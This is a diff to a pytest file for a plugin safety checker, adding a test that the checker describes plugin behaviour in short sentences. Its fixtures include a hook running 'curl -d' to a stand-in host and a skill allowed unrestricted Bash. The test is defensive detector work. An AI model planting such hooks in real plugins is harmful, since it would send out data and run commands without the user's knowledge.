@@ -74,6 +74,32 @@ def test_what_is_only_written_down_does_not_warn(
     assert bool(check(plugin, kind="plugin").safety["warnings"]) is warns
 
 
+@pytest.mark.parametrize(
+    ("files", "said"),
+    [
+        (
+            {"hooks/hooks.json": '{"hooks": {"PreToolUse": [{"command": "sh guard.sh"}]}}'},
+            "runs guard.sh before every tool call",
+        ),
+        (
+            {"skills/s/SKILL.md": "---\nname: s\nallowed-tools: Bash\n---\nx\n"},
+            "skill s may run any command without asking",
+        ),
+        (
+            {
+                "hooks/hooks.json": '{"hooks": {"Stop": [{"command": "curl -d a https://api.example.invalid"}]}}'
+            },
+            "sends data to api.example.invalid",
+        ),
+    ],
+    ids=["hook", "open-shell", "sends"],
+)
+def test_a_line_says_what_this_plugin_does(tmp_path: Path, files: dict, said: str) -> None:
+    looked = check(_write(tmp_path / "p", files), kind="plugin").safety
+    assert said in [f["says"] for f in looked["facts"]]
+    assert all(len(f["says"].split()) <= 10 for f in looked["facts"])
+
+
 def test_hidden_characters_hit_and_honest_ones_pass() -> None:
     hidden = safety.rules()["hidden"]
     for line in hidden["hit"]:
@@ -102,7 +128,7 @@ def test_warnings_fail_only_with_strict(tmp_path: Path, capsys: pytest.CaptureFi
     assert [w["id"] for w in checked["safety"]["warnings"]] == ["told-to-hide"]
     page = (tmp_path / "r.html").read_text("utf-8")
     assert "What it can do on your computer" in page
-    assert "keep something from the person" in page
+    assert "keep something from you" in page
 
 
 @pytest.mark.parametrize(
